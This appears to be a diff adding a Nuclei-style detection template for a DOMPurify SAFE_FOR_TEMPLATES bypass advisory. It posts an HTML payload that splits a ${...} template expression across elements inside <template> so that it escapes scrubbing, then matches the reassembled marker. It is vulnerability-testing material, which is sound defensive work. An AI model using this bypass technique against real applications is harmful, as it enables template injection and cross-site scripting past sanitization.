@@ -1,0 +1,47 @@
+id: ghsa-gvmj-g25r-r7wr-harness
+
+info:
+  name: DOMPurify SAFE_FOR_TEMPLATES bypass in <template> content (GHSA-gvmj-g25r-r7wr)
+  author: oneday-lab
+  severity: medium
+  description: |
+    DOMPurify with SAFE_FOR_TEMPLATES: true and a DOM output mode (RETURN_DOM,
+    RETURN_DOM_FRAGMENT or IN_PLACE) does not scrub template expressions that
+    only form after adjacent text nodes inside <template>.content are merged.
+    The final _scrubTemplateExpressions pass walks with a NodeIterator and
+    node.normalize(), neither of which descends into the template content
+    DocumentFragment. The harness sanitizes the request body and echoes the
+    first <template>'s content after normalize(); a vulnerable build returns
+    the reassembled ${...} expression, a fixed build returns a blanked string.
+  reference:
+    - https://github.com/cure53/DOMPurify/security/advisories/GHSA-gvmj-g25r-r7wr
+    - https://github.com/advisories/GHSA-gvmj-g25r-r7wr
+  classification:
+    cvss-metrics: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N
+    cve-id: CVE-2026-65900
+    cwe-id: CWE-79
+  tags: cve,cve2026,oneday,library,dompurify,harness,ghsa
+
+variables:
+  marker: "{DOMPURIFY_TEMPLATE_BYPASS_7f3a}"
+
+http:
+  - method: POST
+    path:
+      - "{{BaseURL}}/sanitize"
+    headers:
+      Content-Type: text/plain
+    body: "<p>x</p><template><x-a>$</x-a><x-b>{{marker}}</x-b></template>"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - '"template_found":true'
+      - type: word
+        part: body
+        words:
+          - '"template_text":"${DOMPURIFY_TEMPLATE_BYPASS_7f3a}"'
